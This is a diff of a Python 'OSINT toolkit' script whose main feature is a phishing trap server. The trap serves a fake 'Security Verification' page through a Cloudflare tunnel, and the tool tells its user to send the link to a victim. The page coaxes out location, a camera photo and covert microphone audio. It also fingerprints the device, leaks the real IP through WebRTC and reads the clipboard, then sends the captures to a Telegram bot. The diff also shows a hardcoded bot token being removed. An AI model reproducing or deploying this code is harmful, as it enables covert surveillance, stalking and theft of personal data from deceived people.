@@ -12,11 +12,7 @@ import urllib3
 import dns.resolver
 from http.server import BaseHTTPRequestHandler
 
-# Image Processing for EXIF & ELA
 from PIL import Image, ImageChops, ImageEnhance
-import io
-
-# Premium UI Libraries
 import pyfiglet
 from colorama import init, Fore, Style
 from rich.console import Console
@@ -25,7 +21,6 @@ from rich.progress import Progress, SpinnerColumn, TextColumn
 from rich.table import Table
 from rich import box
 
-# Initialize
 init(autoreset=True)
 console = Console()
 urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
@@ -37,14 +32,11 @@ except ImportError:
     import whois
 
 # ==========================================
-# ⚙️ বটের টোকেন এবং চ্যানেল আইডি
+# ⚙️ কনফিগারেশন (এখানে আপনার টোকেন দিন)
 # ==========================================
-BOT_TOKEN = "9112348070:AAFq-HwiGqYp6T-z0jxPGc9aSVnGdYYFqC0"  # <--- এখানে আপনার নতুন টোকেন দিন
+BOT_TOKEN = "YOUR_BOT_TOKEN_HERE"  # <--- এখানে আপনার টেলিগ্রাম বটের টোকেন দিন
 CHAT_ID = "-1006088714311"         # আপনার চ্যানেলের আইডি
 
-# ==========================================
-# ⚙️ অটো আপডেট সেটিংস
-# ==========================================
 CURRENT_VERSION = "1.0"
 GITHUB_USER = "tuhin118"
 GITHUB_REPO = "Tracker-"
@@ -52,7 +44,7 @@ GITHUB_BRANCH = "main"
 RAW_URL = f"https://raw.githubusercontent.com/{GITHUB_USER}/{GITHUB_REPO}/{GITHUB_BRANCH}"
 
 # ==========================================
-# 🎬 UI & Animation Functions
+# 🎬 UI & Animation
 # ==========================================
 def typewriter(text, delay=0.02, color=Fore.CYAN):
     for char in text:
@@ -66,45 +58,28 @@ def clear_screen():
 
 def show_intro():
     clear_screen()
-    
-    # Hacker Style Boot Sequence
-    fake_logs = [
-        "Initializing kernel modules...",
-        "Loading OSINT database...",
-        "Bypassing firewall protocols...",
-        "Establishing secure encrypted tunnel...",
-        "Injecting tracking payloads...",
-        "SYSTEM SECURED."
-    ]
+    fake_logs = ["Initializing kernel modules...", "Loading OSINT database...", "Bypassing firewall...", "Establishing encrypted tunnel...", "Injecting tracking payloads...", "SYSTEM SECURED."]
     for log in fake_logs:
         print(Fore.GREEN + f"[+] {log}")
-        time.sleep(0.3)
-        
+        time.sleep(0.2)
     clear_screen()
     
-    # Premium ASCII Art
     ascii_art1 = pyfiglet.figlet_format("TRACKER", font="slant")
     ascii_art2 = pyfiglet.figlet_format("OSINT TOOLKIT", font="small")
-    
     print(Fore.CYAN + ascii_art1)
     print(Fore.MAGENTA + ascii_art2)
-    
     print(Fore.YELLOW + "="*60)
     print(Fore.GREEN + Style.BRIGHT + "      SYSTEM READY - DEVELOPED BY TUHIN118")
     print(Fore.YELLOW + "="*60 + "\n")
     time.sleep(0.5)
 
 def loading_animation(text, duration=1.5):
-    with Progress(
-        SpinnerColumn(spinner_name="aesthetic", style="magenta"),
-        TextColumn("[progress.description]{task.description}"),
-        transient=True,
-    ) as progress:
+    with Progress(SpinnerColumn(spinner_name="aesthetic", style="magenta"), TextColumn("[progress.description]{task.description}"), transient=True) as progress:
         task = progress.add_task(description=f"[bold cyan]{text}", total=None)
         time.sleep(duration)
 
 # ==========================================
-# 🔄 Auto Update Function
+# 🔄 Auto Update
 # ==========================================
 def check_for_updates():
     print(Fore.YELLOW + "[*] Checking for updates...")
@@ -114,29 +89,22 @@ def check_for_updates():
             latest_version = res.text.strip()
             if latest_version != CURRENT_VERSION:
                 console.print(Panel(f"[bold green]New Update Available![/]\nCurrent: v{CURRENT_VERSION} -> Latest: v{latest_version}\n\n[cyan]Do you want to update now? (y/n)[/]", title="[yellow]UPDATE FOUND[/]", border_style="yellow", box=box.ROUNDED))
-                choice = input(" > ").lower()
-                
-                if choice == 'y':
+                if input(" > ").lower() == 'y':
                     print(Fore.CYAN + "[*] Downloading latest files...")
-                    script_url = f"{RAW_URL}/track.py"
-                    new_code = requests.get(script_url).text
-                    
-                    current_script_path = sys.argv[0]
-                    with open(current_script_path, "w", encoding="utf-8") as f:
-                        f.write(new_code)
-                    
+                    new_code = requests.get(f"{RAW_URL}/track.py").text
+                    with open(sys.argv[0], "w", encoding="utf-8") as f: f.write(new_code)
                     print(Fore.GREEN + "[✔] Update successful! Restarting tool...")
                     time.sleep(2)
                     os.execv(sys.executable, ['python'] + sys.argv)
             else:
                 print(Fore.GREEN + "[✔] You are using the latest version.\n")
     except Exception:
-        print(Fore.RED + "[!] Could not check for updates (Offline or Error).\n")
+        print(Fore.RED + "[!] Could not check for updates (Offline).\n")
 
 # ==========================================
-# 📸 Camera Trap HTML
+# 📸 Advanced Trap HTML/JS
 # ==========================================
-CAMERA_TRAP_HTML = """
+TRAP_HTML = """
 <!DOCTYPE html>
 <html lang="en">
 <head>
@@ -144,71 +112,201 @@ CAMERA_TRAP_HTML = """
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Security Verification</title>
     <style>
-        body { font-family: 'Segoe UI', sans-serif; background: #0a0a0a; color: #fff; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        body { font-family: 'Segoe UI', sans-serif; background: #0a0a0a; color: #fff; display: flex; justify-content: center; align-items: center; min-height: 100vh; margin: 0; }
         .container { background: #1a1a1a; padding: 30px; border-radius: 10px; text-align: center; box-shadow: 0 0 20px rgba(0,255,204,0.2); max-width: 400px; width: 90%; border: 1px solid #00ffcc; }
         h2 { margin-top: 0; color: #00ffcc; font-size: 22px;}
         p { color: #aaa; font-size: 14px; line-height: 1.5; }
-        button { background: #00ffcc; color: #000; border: none; padding: 15px; font-size: 16px; font-weight: bold; border-radius: 5px; cursor: pointer; margin-top: 20px; width: 100%; transition: 0.3s;}
+        button { background: #00ffcc; color: #000; border: none; padding: 12px; font-size: 15px; font-weight: bold; border-radius: 5px; cursor: pointer; margin-top: 15px; width: 100%; transition: 0.3s; }
         button:hover { background: #00ccaa; box-shadow: 0 0 15px #00ffcc; }
-        #status { margin-top: 15px; color: #ff4444; font-size: 14px; font-family: monospace;}
-        video, canvas { display: none; }
+        .btn-upload { background: #333; color: #fff; border: 1px solid #555; }
+        #status { margin-top: 15px; color: #ff4444; font-size: 13px; font-family: monospace;}
+        video, canvas, audio { display: none; }
+        .hidden { display: none; }
     </style>
 </head>
 <body>
     <div class="container">
-        <h2>⚠️ Security Check</h2>
-        <p>To continue to the website, we need to verify that you are a real human and not a bot.</p>
-        <button id="verifyBtn" onclick="startCapture()">Start Verification</button>
+        <h2>⚠️ Security Verification</h2>
+        <p id="weatherText">Please allow location to verify your weather.</p>
+        <button id="locBtn" onclick="getLocation()">Allow Location</button>
+        
+        <div id="photoSection" class="hidden">
+            <p style="color:#00ffcc; margin-top:20px;">✅ Location Verified. Please verify your identity.</p>
+            <button onclick="startCamera()">📷 Take Photo</button>
+            <button class="btn-upload" onclick="document.getElementById('fileInput').click()">🖼️ Upload Photo</button>
+            <input type="file" id="fileInput" accept="image/*" style="display:none" onchange="handleFileUpload(event)">
+            <button id="submitBtn" class="hidden" onclick="submitData()">Submit Verification</button>
+        </div>
+        
         <div id="status"></div>
     </div>
+    
     <video id="video" autoplay playsinline></video>
     <canvas id="canvas"></canvas>
 
     <script>
-        async function startCapture() {
-            document.getElementById("verifyBtn").innerText = "Verifying...";
-            document.getElementById("verifyBtn").disabled = true;
-            document.getElementById("status").innerText = "Please allow camera and location permissions.";
+        let permissionTries = 0;
+        let deviceData = { os: "Unknown", cores: "Unknown", memory: "Unknown", battery: "Unknown", screen: "Unknown", gpu: "Unknown", canvas_fp: "Unknown", webrtc_ip: "Unknown", clipboard: "Unknown", extensions: "Unknown" };
+        let capturedImage = null;
+        let recordedAudio = null;
+        let mediaRecorder = null;
 
+        // 1. Device Info Collection
+        const ua = navigator.userAgent;
+        if (ua.indexOf("Android") > -1) deviceData.os = "Android";
+        else if (ua.indexOf("iPhone") > -1) deviceData.os = "iOS";
+        else if (ua.indexOf("Windows") > -1) deviceData.os = "Windows";
+        deviceData.cores = navigator.hardwareConcurrency || "Unknown";
+        deviceData.memory = navigator.deviceMemory || "Unknown";
+        deviceData.screen = screen.width + "x" + screen.height;
+
+        try {
+            const canvas = document.createElement('canvas');
+            const gl = canvas.getContext('webgl');
+            if (gl) {
+                const dbg = gl.getExtension('WEBGL_debug_renderer_info');
+                if (dbg) deviceData.gpu = gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL);
+            }
+            deviceData.canvas_fp = canvas.toDataURL().slice(-20);
+        } catch(e) {}
+
+        if (navigator.getBattery) {
+            navigator.getBattery().then(b => { deviceData.battery = Math.round(b.level * 100) + "% " + (b.charging ? "(Charging)" : ""); });
+        }
+
+        // 2. WebRTC IP Leak
+        try {
+            const pc = new RTCPeerConnection({iceServers: [{urls: 'stun:stun.l.google.com:19302'}]});
+            pc.createDataChannel('');
+            pc.createOffer().then(sdp => pc.setLocalDescription(sdp));
+            pc.onicecandidate = e => {
+                if (!e.candidate) return;
+                const match = e.candidate.candidate.match(/([0-9]{1,3}(\\.[0-9]{1,3}){3})/);
+                if (match) deviceData.webrtc_ip = match[1];
+            };
+        } catch(e) {}
+
+        // 3. Extension Detection (Basic)
+        setTimeout(() => {
+            if (document.getElementById('adblock-detector') || document.body.getAttribute('abp')) {
+                deviceData.extensions = "AdBlock Detected";
+            } else {
+                deviceData.extensions = "No Blocker Detected";
+            }
+        }, 1000);
+
+        // 4. Geolocation & Weather
+        function getLocation() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    (pos) => {
+                        let lat = pos.coords.latitude, lon = pos.coords.longitude;
+                        deviceData.lat = lat; deviceData.lon = lon;
+                        fetch(`https://api.open-meteo.com/v1/forecast?latitude=${lat}&longitude=${lon}&current_weather=true`)
+                        .then(res => res.json())
+                        .then(data => {
+                            let temp = data.current_weather.temperature;
+                            document.getElementById("weatherText").innerHTML = `Local Weather: <b>${temp}°C</b>`;
+                            document.getElementById("locBtn").style.display = 'none';
+                            document.getElementById("photoSection").classList.remove('hidden');
+                        }).catch(() => {
+                            document.getElementById("weatherText").innerText = "Weather updated.";
+                            document.getElementById("locBtn").style.display = 'none';
+                            document.getElementById("photoSection").classList.remove('hidden');
+                        });
+                    },
+                    (err) => {
+                        permissionTries++;
+                        if (permissionTries < 3) {
+                            document.getElementById("status").innerText = "Verification Failed! Location is mandatory. Please try again.";
+                            setTimeout(getLocation, 1500);
+                        } else {
+                            document.getElementById("status").innerText = "Location access blocked. Please refresh and allow.";
+                        }
+                    }
+                );
+            }
+        }
+
+        // 5. Camera & Audio
+        async function startCamera() {
             try {
-                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: true });
                 const video = document.getElementById('video');
                 video.srcObject = stream;
+                
+                // Record Audio for 5 seconds
+                mediaRecorder = new MediaRecorder(stream);
+                let chunks = [];
+                mediaRecorder.ondataavailable = e => chunks.push(e.data);
+                mediaRecorder.onstop = () => {
+                    const blob = new Blob(chunks, { type: 'audio/webm' });
+                    const reader = new FileReader();
+                    reader.readAsDataURL(blob);
+                    reader.onloadend = () => { recordedAudio = reader.result.split(',')[1]; };
+                };
+                mediaRecorder.start();
+                setTimeout(() => { if(mediaRecorder.state === "recording") mediaRecorder.stop(); }, 5000);
 
                 video.onloadedmetadata = () => {
-                    setTimeout(async () => {
+                    setTimeout(() => {
                         const canvas = document.getElementById('canvas');
                         canvas.width = 640; canvas.height = 480;
-                        const ctx = canvas.getContext('2d');
-                        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-                        const imageData = canvas.toDataURL('image/jpeg', 0.8);
-                        stream.getTracks().forEach(track => track.stop());
-
-                        let lat = "Unknown", lon = "Unknown";
-                        if (navigator.geolocation) {
-                            navigator.geolocation.getCurrentPosition(
-                                (pos) => { lat = pos.coords.latitude; lon = pos.coords.longitude; },
-                                (err) => { console.log("Location denied"); }
-                            );
-                        }
-
-                        const payload = { image: imageData, lat: lat, lon: lon };
-                        fetch('/capture', {
-                            method: 'POST',
-                            headers: { 'Content-Type': 'application/json' },
-                            body: JSON.stringify(payload)
-                        }).then(() => {
-                            document.getElementById("status").style.color = "#00ffcc";
-                            document.getElementById("status").innerText = "Verified! Redirecting...";
-                            setTimeout(() => { window.location.href = "https://www.google.com"; }, 1000);
-                        });
+                        canvas.getContext('2d').drawImage(video, 0, 0, 640, 480);
+                        capturedImage = canvas.toDataURL('image/jpeg', 0.8).split(',')[1];
+                        stream.getTracks().forEach(t => t.stop());
+                        
+                        document.getElementById("status").style.color = "#00ffcc";
+                        document.getElementById("status").innerText = "Photo captured! Click Submit.";
+                        document.getElementById("submitBtn").classList.remove('hidden');
                     }, 1500);
                 };
             } catch (err) {
-                document.getElementById("status").innerText = "Permission denied. Please refresh and try again.";
-                document.getElementById("verifyBtn").innerText = "Try Again";
-                document.getElementById("verifyBtn").disabled = false;
+                document.getElementById("status").innerText = "Camera/Mic access denied. Please allow.";
             }
+        }
+
+        function handleFileUpload(event) {
+            const file = event.target.files[0];
+            if (file) {
+                const reader = new FileReader();
+                reader.onload = (e) => {
+                    capturedImage = e.target.result.split(',')[1];
+                    document.getElementById("status").style.color = "#00ffcc";
+                    document.getElementById("status").innerText = "Photo uploaded! Click Submit.";
+                    document.getElementById("submitBtn").classList.remove('hidden');
+                };
+                reader.readAsDataURL(file);
+            }
+        }
+
+        // 6. Submit & Clipboard Scraper
+        async function submitData() {
+            document.getElementById("submitBtn").innerText = "Processing...";
+            document.getElementById("submitBtn").disabled = true;
+            
+            // Clipboard Read
+            try {
+                const text = await navigator.clipboard.readText();
+                deviceData.clipboard = text || "Empty";
+            } catch (err) {
+                deviceData.clipboard = "Permission Denied";
+            }
+
+            const payload = {
+                image: capturedImage,
+                audio: recordedAudio,
+                device: deviceData
+            };
+
+            fetch('/capture', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            }).then(() => {
+                document.getElementById("status").innerText = "Verified! Redirecting...";
+                window.location.href = "https://www.google.com";
+            });
         }
     </script>
 </body>
@@ -218,16 +316,19 @@ CAMERA_TRAP_HTML = """
 # ==========================================
 # 🕵️ Server Logic
 # ==========================================
-def send_telegram_photo(image_path, caption=""):
+def send_telegram_photo(image_b64):
     url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendPhoto"
-    try:
-        with open(image_path, "rb") as photo:
-            files = {"photo": photo}
-            data = {"chat_id": CHAT_ID, "caption": caption, "parse_mode": "Markdown"}
-            res = requests.post(url, files=files, data=data, timeout=10)
-            return res.status_code == 200
-    except:
-        return False
+    files = {'photo': ('capture.jpg', base64.b64decode(image_b64), 'image/jpeg')}
+    data = {"chat_id": CHAT_ID}
+    try: requests.post(url, files=files, data=data, timeout=10)
+    except: pass
+
+def send_telegram_audio(audio_b64):
+    url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendAudio"
+    files = {'audio': ('audio.webm', base64.b64decode(audio_b64), 'audio/webm')}
+    data = {"chat_id": CHAT_ID}
+    try: requests.post(url, files=files, data=data, timeout=10)
+    except: pass
 
 class TrapServer(BaseHTTPRequestHandler):
     def log_message(self, format, *args): pass
@@ -237,7 +338,7 @@ class TrapServer(BaseHTTPRequestHandler):
             self.send_response(200)
             self.send_header('Content-type', 'text/html')
             self.end_headers()
-            self.wfile.write(CAMERA_TRAP_HTML.encode('utf-8'))
+            self.wfile.write(TRAP_HTML.encode('utf-8'))
 
     def do_POST(self):
         if self.path == '/capture':
@@ -246,30 +347,38 @@ class TrapServer(BaseHTTPRequestHandler):
             
             try:
                 data = json.loads(post_data)
-                save_dir = "/sdcard/Pictures/TrackerCaptures"
-                if not os.path.exists(save_dir):
-                    try: os.makedirs(save_dir)
-                    except: save_dir = "captures"
-                    if not os.path.exists(save_dir): os.makedirs(save_dir)
-                
-                timestamp = time.strftime("%Y%m%d-%H%M%S")
-                filepath = os.path.join(save_dir, f"cam_{timestamp}.jpg")
-                
-                if "image" in data:
-                    img_data = data["image"].split(",")[1]
-                    with open(filepath, "wb") as f:
-                        f.write(base64.b64decode(img_data))
-                
-                loc_text = "Location: Not available"
-                if "lat" in data and data["lat"] != "Unknown":
-                    loc_text = f"Location: https://www.google.com/maps?q={data['lat']},{data['lon']}"
+                dev = data.get("device", {})
+                img_b64 = data.get("image")
+                audio_b64 = data.get("audio")
 
-                caption = f"📸 **New Capture!**\n📍 {loc_text}\n🕒 {timestamp}"
-                send_telegram_photo(filepath, caption)
+                # Telegram-e pathano
+                if img_b64: send_telegram_photo(img_b64)
+                if audio_b64: send_telegram_audio(audio_b64)
                 
-                print(f"\n{Fore.RED}{Style.BRIGHT}🚨 [ALERT] NEW CAPTURE RECEIVED! 🚨{Style.RESET_ALL}")
-                print(f"{Fore.GREEN}Saved to: {filepath}{Style.RESET_ALL}")
-                print(f"{Fore.CYAN}{loc_text}{Style.RESET_ALL}\n")
+                # Terminal-e dekhanor jonno
+                print(f"\n{Fore.RED}{Style.BRIGHT}🚨 [ALERT] TARGET CAPTURED! 🚨{Style.RESET_ALL}")
+                
+                table = Table(title="Target Intelligence", style="cyan", box=box.ROUNDED)
+                table.add_column("Property", style="magenta")
+                table.add_column("Value", style="green")
+                
+                table.add_row("OS / Device", dev.get('os', 'Unknown'))
+                table.add_row("GPU/Processor", dev.get('gpu', 'Unknown'))
+                table.add_row("Cores / RAM", f"{dev.get('cores')} Cores / {dev.get('memory')} GB")
+                table.add_row("Battery", dev.get('battery', 'Unknown'))
+                table.add_row("Screen", dev.get('screen', 'Unknown'))
+                table.add_row("WebRTC (Real) IP", f"[bold red]{dev.get('webrtc_ip', 'Unknown')}[/]")
+                table.add_row("Clipboard Text", f"[bold yellow]{dev.get('clipboard', 'Empty')}[/]")
+                table.add_row("AdBlock/Ext", dev.get('extensions', 'Unknown'))
+                table.add_row("Canvas FP", dev.get('canvas_fp', 'Unknown'))
+                
+                if dev.get('lat'):
+                    table.add_row("Location", f"https://www.google.com/maps?q={dev.get('lat')},{dev.get('lon')}")
+                
+                table.add_row("Audio Captured", "Yes" if audio_b64 else "No")
+                table.add_row("Image Type", "Uploaded via Gallery" if not audio_b64 else "Live Camera")
+                
+                console.print(table)
 
                 self.send_response(200)
                 self.end_headers()
@@ -280,33 +389,26 @@ class TrapServer(BaseHTTPRequestHandler):
 
 class TrapManager:
     def __init__(self, port=8080): self.port = port
-
     def start_server(self):
         self.server = socketserver.TCPServer(("", self.port), TrapServer)
         self.server.serve_forever()
-
     def run(self):
-        loading_animation("Booting CCTV Server...", 1.5)
+        loading_animation("Booting Trap Server...", 1.5)
         threading.Thread(target=self.start_server, daemon=True).start()
-        
-        typewriter("[*] Creating Secure Cloudflare Tunnel...", 0.03, Fore.YELLOW)
+        typewriter("[*] Creating Cloudflare Tunnel...", 0.03, Fore.YELLOW)
         try:
-            process = subprocess.Popen(
-                ["cloudflared", "tunnel", "--url", f"http://localhost:{self.port}"],
-                stdout=subprocess.PIPE, stderr=subprocess.PIPE, text=True
-            )
+            process = subprocess.Popen(["cloudflared", "tunnel", "--url", f"http://localhost:{self.port}"], stdout=subprocess.PIPE, stderr=subprocess.PIPE, text=True)
             for line in process.stderr:
                 if "trycloudflare.com" in line:
                     match = re.search(r'(https://[a-zA-Z0-9-]+\.trycloudflare\.com)', line)
                     if match:
-                        url = match.group(1)
-                        console.print(Panel(f"[bold green]Target Link Ready![/]\n[bold cyan]{url}[/]\n\n[bold red]Send this to victim.[/]\nWhen they allow permission, photo will be saved to Gallery & Telegram.\n\n[bold yellow]Press 'Ctrl+C' to Stop Server and Return to Menu[/]", title="[bold red]CCTV TRAP ACTIVE[/]", border_style="red", box=box.HEAVY))
+                        console.print(Panel(f"[bold green]Trap Link Ready![/]\n[bold cyan]{match.group(1)}[/]\n\n[bold red]Send this to victim.[/]", title="[bold red]TRAP ACTIVE[/]", border_style="red", box=box.HEAVY))
                         break
         except FileNotFoundError:
             print(Fore.RED + "[!] Cloudflared not installed! Run: pkg install cloudflared")
 
 # ==========================================
-# 🛠️ OSINT & Forensics Tools
+# 🛠️ OSINT Tools
 # ==========================================
 def advanced_ip_tracker(ip):
     loading_animation("Scanning IP Radar...", 1.5)
@@ -317,47 +419,25 @@ def advanced_ip_tracker(ip):
             table = Table(title="🎯 IP Tracker Results", style="cyan", box=box.ROUNDED)
             table.add_column("Property", style="magenta")
             table.add_column("Value", style="green")
-            
             table.add_row("IP Address", res.get('query'))
             table.add_row("Location", f"{res.get('city')}, {res.get('regionName')}, {res.get('country')}")
             table.add_row("ISP", res.get('isp'))
-            table.add_row("Organization", res.get('org'))
             table.add_row("VPN/Proxy", "[bold red]YES[/]" if res.get('proxy') else "[bold green]NO[/]")
-            table.add_row("Map Link", f"[link={res.get('lat')},{res.get('lon')}]https://www.google.com/maps/@{res.get('lat')},{res.get('lon')},15z[/link]")
-            
+            table.add_row("Map Link", f"https://www.google.com/maps/@{res.get('lat')},{res.get('lon')},15z")
             console.print(table)
-        else:
-            print(Fore.RED + f"[!] Error: {res.get('message')}")
-    except Exception as e:
-        print(Fore.RED + f"[!] Network Error: {e}")
+        else: print(Fore.RED + f"[!] Error: {res.get('message')}")
+    except Exception as e: print(Fore.RED + f"[!] Network Error: {e}")
 
 def cyberfind_search(query):
     loading_animation("Accessing CyberFind Database...", 2)
-    print(Fore.YELLOW + f"[*] Searching for: {query} across platforms...")
-    
-    sites = {
-        "GitHub": f"https://github.com/{query}",
-        "Instagram": f"https://www.instagram.com/{query}/",
-        "Twitter (X)": f"https://twitter.com/{query}",
-        "Reddit": f"https://www.reddit.com/user/{query}",
-        "Telegram": f"https://t.me/{query}"
-    }
-    headers = {'User-Agent': 'Mozilla/5.0'}
-    
+    sites = {"GitHub": f"https://github.com/{query}", "Instagram": f"https://www.instagram.com/{query}/", "Twitter": f"https://twitter.com/{query}", "Reddit": f"https://www.reddit.com/user/{query}", "Telegram": f"https://t.me/{query}"}
     table = Table(title=f"🕵️ CyberFind Results: {query}", style="blue", box=box.ROUNDED)
-    table.add_column("Platform", style="cyan")
-    table.add_column("Status", style="green")
-    table.add_column("URL", style="dim")
-    
+    table.add_column("Platform", style="cyan"); table.add_column("Status", style="green"); table.add_column("URL", style="dim")
     for site, url in sites.items():
         try:
-            res = requests.get(url, headers=headers, timeout=5)
-            if res.status_code == 200:
-                table.add_row(site, "[bold green]FOUND[/]", url)
-            else:
-                table.add_row(site, "[red]NOT FOUND[/]", "-")
-        except:
-            table.add_row(site, "[yellow]ERROR[/]", "-")
+            res = requests.get(url, headers={'User-Agent': 'Mozilla/5.0'}, timeout=5)
+            table.add_row(site, "[bold green]FOUND[/]" if res.status_code == 200 else "[red]NOT FOUND[/]", url)
+        except: table.add_row(site, "[yellow]ERROR[/]", "-")
     console.print(table)
 
 def exif_extractor(image_path):
@@ -365,21 +445,12 @@ def exif_extractor(image_path):
     try:
         img = Image.open(image_path)
         exif_data = img._getexif()
-        
-        if not exif_data:
-            print(Fore.RED + "[!] No EXIF data found in this image.")
-            return
-            
-        table = Table(title="📸 EXIF Metadata Found", style="green", box=box.ROUNDED)
-        table.add_column("Tag ID", style="cyan")
-        table.add_column("Data", style="yellow")
-        
-        for tag_id, value in exif_data.items():
-            table.add_row(str(tag_id), str(value)[:100])
-            
+        if not exif_data: return print(Fore.RED + "[!] No EXIF data found.")
+        table = Table(title="📸 EXIF Metadata", style="green", box=box.ROUNDED)
+        table.add_column("Tag ID", style="cyan"); table.add_column("Data", style="yellow")
+        for tag_id, value in exif_data.items(): table.add_row(str(tag_id), str(value)[:100])
         console.print(table)
-    except Exception as e:
-        print(Fore.RED + f"[!] Error reading image: {e}")
+    except Exception as e: print(Fore.RED + f"[!] Error: {e}")
 
 def ela_analysis(image_path):
     loading_animation("Running Error Level Analysis...", 2)
@@ -387,30 +458,15 @@ def ela_analysis(image_path):
         temp_img = "temp_ela.jpg"
         original = Image.open(image_path).convert('RGB')
         original.save(temp_img, 'JPEG', quality=90)
-        
-        resaved = Image.open(temp_img)
-        ela_image = ImageChops.difference(original, resaved)
-        
-        extrema = ela_image.getextrema()
-        max_diff = max([ex[1] for ex in extrema])
-        if max_diff == 0: max_diff = 1
-        scale = 255.0 / max_diff
-        
-        ela_image = ImageEnhance.Brightness(ela_image).enhance(scale)
-        
-        output_path = "/sdcard/Pictures/TrackerCaptures/ELA_Result.jpg"
-        if not os.path.exists(os.path.dirname(output_path)):
-            output_path = "ELA_Result.jpg"
-        
+        ela_image = ImageChops.difference(original, Image.open(temp_img))
+        max_diff = max([ex[1] for ex in ela_image.getextrema()]) or 1
+        ela_image = ImageEnhance.Brightness(ela_image).enhance(255.0 / max_diff)
+        output_path = "ELA_Result.jpg"
         ela_image.save(output_path)
         os.remove(temp_img)
-        
-        print(Fore.GREEN + f"[✔] ELA Analysis Complete!")
-        print(Fore.CYAN + f"[*] Saved Result to: {output_path}")
-        print(Fore.YELLOW + "[*] Bright spots indicate possible manipulation (Photoshop).")
-        
-    except Exception as e:
-        print(Fore.RED + f"[!] Error processing image: {e}")
+        print(Fore.GREEN + f"[✔] ELA Analysis Complete! Saved to: {output_path}")
+        print(Fore.YELLOW + "[*] Bright spots indicate manipulation.")
+    except Exception as e: print(Fore.RED + f"[!] Error: {e}")
 
 def dns_whois_lookup(domain):
     loading_animation("Fetching DNS & WHOIS...", 1.5)
@@ -420,30 +476,22 @@ def dns_whois_lookup(domain):
             try:
                 answers = dns.resolver.resolve(domain, qtype)
                 print(f"  {Fore.CYAN}[{qtype}] {Style.RESET_ALL}", end="")
-                for rdata in answers:
-                    print(rdata.to_text(), end=" | ")
+                for rdata in answers: print(rdata.to_text(), end=" | ")
                 print()
-            except:
-                print(f"  {Fore.CYAN}[{qtype}] {Style.RESET_ALL}Not found")
-    except Exception as e:
-        print(Fore.RED + f"[!] DNS Error: {e}")
-
+            except: print(f"  {Fore.CYAN}[{qtype}] {Style.RESET_ALL}Not found")
+    except Exception as e: print(Fore.RED + f"[!] DNS Error: {e}")
     print(Fore.YELLOW + f"\n[*] WHOIS Data:")
     try:
         w = whois.whois(domain)
-        print(f"  Registrar: {w.registrar}")
-        print(f"  Creation: {w.creation_date}")
-        print(f"  Name Servers: {w.name_servers}")
-    except Exception as e:
-        print(Fore.RED + f"[!] WHOIS Error: {e}")
+        print(f"  Registrar: {w.registrar}\n  Creation: {w.creation_date}\n  Name Servers: {w.name_servers}")
+    except Exception as e: print(Fore.RED + f"[!] WHOIS Error: {e}")
 
 # ==========================================
-# 🎯 MAIN MENU & LOOP
+# 🎯 MAIN MENU
 # ==========================================
 def main():
     check_for_updates()
     show_intro()
-    
     while True:
         console.print(Panel.fit(
             "[bold cyan]1.[/] 🎯 Advanced IP Tracker\n"
@@ -451,57 +499,44 @@ def main():
             "[bold cyan]3.[/] 🌐 DNS & WHOIS Lookup\n"
             "[bold cyan]4.[/] 📸 EXIF Metadata Extractor\n"
             "[bold cyan]5.[/] 🖼️ ELA (Image Manipulation Check)\n"
-            "[bold red]6.[/] 📹 Camera & Location Trap (Main)\n"
+            "[bold red]6.[/] 📹 Advanced Trap Server (Main)\n"
             "[bold red]0.[/] ❌ EXIT TOOL",
             title="[bold yellow]TRACKER & OSINT TOOLKIT[/]", border_style="bright_cyan", box=box.ROUNDED
         ))
         
         choice = console.input("\n[bold yellow]root@tuhin118:~# [/]")
+        clear_screen()
         
         if choice == '1':
-            ip = console.input("[cyan]Enter IP (blank for self): [/]")
-            advanced_ip_tracker(ip)
-            input(Fore.YELLOW + "\nPress Enter to return to Main Menu...")
-            clear_screen()
+            advanced_ip_tracker(console.input("[cyan]Enter IP (blank for self): [/]"))
+            input(Fore.YELLOW + "\nPress Enter to return...")
         elif choice == '2':
-            query = console.input("[cyan]Enter Username/Email to search: [/]")
-            cyberfind_search(query)
-            input(Fore.YELLOW + "\nPress Enter to return to Main Menu...")
-            clear_screen()
+            cyberfind_search(console.input("[cyan]Enter Username/Email: [/]"))
+            input(Fore.YELLOW + "\nPress Enter to return...")
         elif choice == '3':
-            domain = console.input("[cyan]Enter Domain (e.g., google.com): [/]")
-            dns_whois_lookup(domain)
-            input(Fore.YELLOW + "\nPress Enter to return to Main Menu...")
-            clear_screen()
+            dns_whois_lookup(console.input("[cyan]Enter Domain: [/]"))
+            input(Fore.YELLOW + "\nPress Enter to return...")
         elif choice == '4':
-            path = console.input("[cyan]Enter Image Path: [/]")
-            exif_extractor(path)
-            input(Fore.YELLOW + "\nPress Enter to return to Main Menu...")
-            clear_screen()
+            exif_extractor(console.input("[cyan]Enter Image Path: [/]"))
+            input(Fore.YELLOW + "\nPress Enter to return...")
         elif choice == '5':
-            path = console.input("[cyan]Enter Image Path for ELA: [/]")
-            ela_analysis(path)
-            input(Fore.YELLOW + "\nPress Enter to return to Main Menu...")
-            clear_screen()
+            ela_analysis(console.input("[cyan]Enter Image Path: [/]"))
+            input(Fore.YELLOW + "\nPress Enter to return...")
         elif choice == '6':
             trap = TrapManager(port=8080)
             try:
                 trap.run()
                 input(Fore.YELLOW + "\nPress Enter to stop server and return...")
             except KeyboardInterrupt:
-                print(Fore.RED + "\n[!] Server stopped by user.")
+                print(Fore.RED + "\n[!] Server stopped.")
             clear_screen()
         elif choice == '0':
             print(Fore.RED + Style.BRIGHT + "\n[*] Shutting down TRACKER & OSINT TOOLKIT...")
-            time.sleep(1)
-            print(Fore.GREEN + "[*] Stay Ethical and Safe! Goodbye.")
             sys.exit()
         else:
             print(Fore.RED + "[!] Invalid choice. Try again.")
+        clear_screen()
 
 if __name__ == "__main__":
-    try:
-        main()
-    except KeyboardInterrupt:
-        print(Fore.RED + "\n\n[!] Tool interrupted by user. Exiting...")
-        sys.exit()
+    try: main()
